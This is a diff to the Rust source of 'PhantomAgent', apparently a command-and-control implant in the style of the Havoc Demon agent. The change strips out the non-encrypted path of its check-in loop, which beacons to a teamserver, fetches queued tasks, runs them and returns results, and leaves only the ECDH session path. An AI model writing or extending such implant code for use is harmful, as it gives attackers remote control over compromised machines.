@@ -6,7 +6,6 @@ use tracing::warn;
 use super::PhantomAgent;
 use crate::command::{PendingCallback, execute};
 use crate::error::PhantomError;
-use crate::protocol::{build_callback_packet, callback_ctr_blocks};
 
 /// Build a [`DemonPackage`] for each callback in order (single ECDH `DemonMessage` batch).
 fn demon_packages_for_callbacks(
@@ -26,109 +25,16 @@ fn demon_packages_for_callbacks(
 
 /// Returns whether `callbacks` includes an Exit reply (only meaningful after the batch was sent successfully).
 ///
-/// Mirrors non-ECDH [`PhantomAgent::checkin`], which sets exit only per successful `send_packet`.
 /// Regression: smartlink-heloe — `exit_requested` must not be set when ECDH batch send fails.
 fn batch_contains_exit_callback(callbacks: &[PendingCallback]) -> bool {
     callbacks.iter().any(|c| matches!(c, PendingCallback::Exit { .. }))
 }
 
 impl PhantomAgent {
-    /// Send a `COMMAND_CHECKIN` heartbeat, then fetch and dispatch queued tasks
-    /// with a separate `COMMAND_GET_JOB` request.
-    ///
-    /// When an ECDH session is active, this sends a single combined session packet
-    /// containing both `CommandCheckin` and `CommandGetJob`, then sends each task’s
-    /// callback batch as one ECDH session packet (one `seq` + one `DemonMessage`
-    /// that may contain several packages, e.g. `CommandProc` + `CommandOutput`).
-    ///
-    /// Without ECDH, mirrors Specter's two-request pattern: the teamserver's
-    /// `handle_checkin` returns no task bytes, so tasks must be fetched via a
-    /// follow-up `CommandGetJob` call.
+    /// Send a `COMMAND_CHECKIN` + `COMMAND_GET_JOB` batch over the ECDH Native v3 session.
     pub async fn checkin(&mut self) -> Result<bool, PhantomError> {
         self.state.poll().await?;
-
-        if self.ecdh_session.is_some() {
-            return self.ecdh_checkin().await;
-        }
-
-        self.flush_pending_callbacks().await?;
-
-        // Send COMMAND_CHECKIN heartbeat; the server always returns an empty body.
-        let packet = build_callback_packet(
-            self.agent_id,
-            &self.session_crypto,
-            self.ctr_offset,
-            self.callback_seq,
-            u32::from(DemonCommand::CommandCheckin),
-            0,
-            &[],
-        )?;
-        let response = self.transport.send(&packet).await;
-        // Advance unless this is a pre-connect failure (server never received the packet).
-        // • Pre-connect (ECONNREFUSED, DNS failure, connect timeout, TLS handshake):
-        //   packet never left the client; server CTR/seq unchanged.  Advancing here
-        //   permanently desynchs (smartlink-1fhji, smartlink-bviim).
-        // • All other failures (TCP-reset, lost response, read timeout): server already
-        //   consumed the packet and advanced its CTR; we MUST advance to stay in sync
-        //   (smartlink-n4kr4).
-        if !matches!(&response, Err(PhantomError::PreConnectFailure(_))) {
-            self.ctr_offset += callback_ctr_blocks(u32::from(DemonCommand::CommandCheckin), 0);
-            self.callback_seq += 1;
-        }
-        let _response = response?;
-
-        // Fetch queued tasks with a separate COMMAND_GET_JOB request.
-        let packages = self.get_job().await?;
-        let no_job_id = u32::from(DemonCommand::CommandNoJob);
-        if packages.iter().any(|pkg| pkg.command_id != no_job_id) {
-            self.mark_interactive_activity();
-        }
-
-        let mut exit_requested = false;
-        for package in packages {
-            execute(&package, &mut self.config, &mut self.state).await?;
-            let mut callbacks = self.state.drain_callbacks();
-            let mut idx = 0;
-            while idx < callbacks.len() {
-                let callback = &callbacks[idx];
-                let payload = callback.payload()?;
-                let packet = build_callback_packet(
-                    self.agent_id,
-                    &self.session_crypto,
-                    self.ctr_offset,
-                    self.callback_seq,
-                    callback.command_id(),
-                    callback.request_id(),
-                    &payload,
-                )?;
-                let send_result = self.send_packet(packet).await;
-                // Advance unless this is a pre-connect failure (server never processed the packet).
-                // See COMMAND_CHECKIN advance above for the full rationale.
-                if !matches!(&send_result, Err(PhantomError::PreConnectFailure(_))) {
-                    self.ctr_offset += callback_ctr_blocks(callback.command_id(), payload.len());
-                    self.callback_seq += 1;
-                }
-                match send_result {
-                    Ok(()) => {
-                        if matches!(callback, PendingCallback::Exit { .. }) {
-                            exit_requested = true;
-                        }
-                        idx += 1;
-                    }
-                    Err(e) => {
-                        warn!(
-                            error = %e,
-                            "failed to send callback; re-queuing remaining — continuing remaining job packages"
-                        );
-                        let tail = callbacks.split_off(idx);
-                        self.state.requeue_callbacks_front(tail);
-                        break;
-                    }
-                }
-            }
-        }
-
-        Ok(exit_requested)
+        self.ecdh_checkin().await
     }
 
     /// ECDH-mode checkin: combines checkin + get_job into one encrypted session packet.
@@ -226,37 +132,7 @@ impl PhantomAgent {
     }
 
     pub(super) async fn flush_pending_callbacks(&mut self) -> Result<(), PhantomError> {
-        if self.ecdh_session.is_some() {
-            return self.ecdh_flush_pending_callbacks().await;
-        }
-        let callbacks = self.state.drain_callbacks();
-        let mut idx = 0;
-        while idx < callbacks.len() {
-            let payload = callbacks[idx].payload()?;
-            let packet = build_callback_packet(
-                self.agent_id,
-                &self.session_crypto,
-                self.ctr_offset,
-                self.callback_seq,
-                callbacks[idx].command_id(),
-                callbacks[idx].request_id(),
-                &payload,
-            )?;
-            let send_result = self.send_packet(packet).await;
-            // Advance unless this is a pre-connect failure (server never processed the packet).
-            // See COMMAND_CHECKIN advance in checkin() for the full rationale.
-            if !matches!(&send_result, Err(PhantomError::PreConnectFailure(_))) {
-                self.ctr_offset += callback_ctr_blocks(callbacks[idx].command_id(), payload.len());
-                self.callback_seq += 1;
-            }
-            if let Err(e) = send_result {
-                warn!(error = %e, "failed to flush callback; re-queuing remaining");
-                self.state.requeue_callbacks_front(callbacks[idx..].to_vec());
-                return Err(e);
-            }
-            idx += 1;
-        }
-        Ok(())
+        self.ecdh_flush_pending_callbacks().await
     }
 }
 
